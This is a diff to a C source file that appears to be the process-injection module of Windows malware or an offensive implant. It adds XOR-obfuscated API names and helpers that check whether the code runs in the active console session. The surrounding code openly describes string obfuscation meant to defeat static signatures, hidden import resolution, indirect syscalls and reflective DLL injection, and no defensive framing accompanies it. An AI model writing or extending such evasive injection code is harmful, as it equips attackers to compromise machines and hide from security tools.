@@ -11,6 +11,9 @@
 /** Maximum wait for the remote thread. */
 enum { INJECTION_THREAD_TIMEOUT_MS = 5000 };
 
+/* Value returned by WTSGetActiveConsoleSessionId when no session is active. */
+#define INJ_SESSION_INVALID 0xFFFFFFFFUL
+
 /*
  * Obfuscated Win32 strings (XOR key 0x5A). The clear API names never appear
  * in the binary, so static signatures cannot match the injection calls.
@@ -64,6 +67,14 @@ static const unsigned char INJ_E_NT_CREATE_THREAD[16] = {
                                                          0x2E, 0x3F, 0x0E, 0x32, 0x28, 0x3F,
                                                          0x3B, 0x3E, 0x1F, 0x22};
 
+static const unsigned char INJ_E_PROCESS_ID_TO_SESSION[20] = {
+    0x0A, 0x28, 0x35, 0x39, 0x3F, 0x29, 0x29, 0x13, 0x3E, 0x0E,
+    0x35, 0x09, 0x3F, 0x29, 0x29, 0x33, 0x35, 0x34, 0x13, 0x3E};
+static const unsigned char INJ_E_ACTIVE_SESSION[28] = {
+    0x0D, 0x0E, 0x09, 0x1D, 0x3F, 0x2E, 0x1B, 0x39, 0x2E, 0x33,
+    0x2C, 0x3F, 0x19, 0x35, 0x34, 0x29, 0x35, 0x36, 0x3F, 0x09,
+    0x3F, 0x29, 0x29, 0x33, 0x35, 0x34, 0x13, 0x3E};
+
 typedef HANDLE(WINAPI *inj_create_remote_thread_fn)(HANDLE, LPSECURITY_ATTRIBUTES, SIZE_T,
                                                     LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
 typedef LPVOID(WINAPI *inj_virtual_alloc_ex_fn)(HANDLE, LPVOID, SIZE_T, DWORD, DWORD);
@@ -73,6 +84,8 @@ typedef HANDLE(WINAPI *inj_open_process_fn)(DWORD, BOOL, DWORD);
 typedef HANDLE(WINAPI *inj_create_snapshot_fn)(DWORD, DWORD);
 typedef BOOL(WINAPI *inj_process32_fn)(HANDLE, LPPROCESSENTRY32);
 typedef BOOL(WINAPI *inj_virtual_protect_ex_fn)(HANDLE, LPVOID, SIZE_T, DWORD, PDWORD);
+typedef BOOL(WINAPI *inj_process_id_to_session_fn)(DWORD, DWORD *);
+typedef DWORD(WINAPI *inj_active_session_fn)(void);
 
 /** Injection APIs resolved at runtime (GetProcAddress) so no clear name or
  * import-table entry exposes the CreateRemoteThread chain. */
@@ -93,6 +106,9 @@ typedef struct inj_apis_s {
     uint32_t ssn_thread;
     /* Indirect-syscall gadget (`syscall; ret` in ntdll); 0 = fall back. */
     uintptr_t gadget;
+    /* Terminal-services session helpers (NULL = unavailable). */
+    inj_process_id_to_session_fn process_id_to_session;
+    inj_active_session_fn active_session;
 } inj_apis_s;
 
 /* void* -> typed function pointer via union punning (no cast, no warning). */
@@ -182,6 +198,36 @@ static bool inj_resolve(inj_apis_s *apis) {
            apis->open_process != NULL && apis->create_snapshot != NULL &&
            apis->process32_first != NULL && apis->process32_next != NULL &&
            apis->virtual_protect_ex != NULL;
+}
+
+/* Resolve the terminal-services helpers without gating ordinary injection: a
+ * missing session API must not break the base injection path. Both
+ * ProcessIdToSessionId and WTSGetActiveConsoleSessionId live in kernel32. */
+static void inj_resolve_session(inj_apis_s *apis) {
+    if (apis == NULL) {
+        return;
+    }
+
+    char kernel32[32] = {0};
+    if (!wr_decode_string(kernel32, sizeof(kernel32), INJ_E_KERNEL32, sizeof(INJ_E_KERNEL32),
+                          INJ_KEY, sizeof(INJ_KEY))) {
+        return;
+    }
+
+    union {
+        void *ptr;
+        inj_process_id_to_session_fn fn;
+    } to_session = {0};
+    union {
+        void *ptr;
+        inj_active_session_fn fn;
+    } active = {0};
+    to_session.ptr = inj_resolve_named(kernel32, INJ_E_PROCESS_ID_TO_SESSION,
+                                       sizeof(INJ_E_PROCESS_ID_TO_SESSION));
+    active.ptr = inj_resolve_named(kernel32, INJ_E_ACTIVE_SESSION,
+                                   sizeof(INJ_E_ACTIVE_SESSION));
+    apis->process_id_to_session = to_session.fn;
+    apis->active_session = active.fn;
 }
 
 /* Direct-syscall wrappers with a kernel32 fallback: when the SSN resolved, run
@@ -423,4 +469,27 @@ injection_status_e injection_reflective(DWORD pid, const BYTE *dll, size_t dll_s
 
     CloseHandle(process);
     return status;
+}
+
+DWORD injection_active_session(void) {
+    inj_apis_s apis = {0};
+    inj_resolve_session(&apis);
+    if (apis.active_session == NULL) {
+        return INJ_SESSION_INVALID;
+    }
+    return apis.active_session();
+}
+
+bool injection_is_active_session(void) {
+    inj_apis_s apis = {0};
+    inj_resolve_session(&apis);
+    if (apis.active_session == NULL || apis.process_id_to_session == NULL) {
+        return false;
+    }
+
+    DWORD session_id = 0U;
+    if (!apis.process_id_to_session(GetCurrentProcessId(), &session_id)) {
+        return false;
+    }
+    return session_id == apis.active_session();
 }
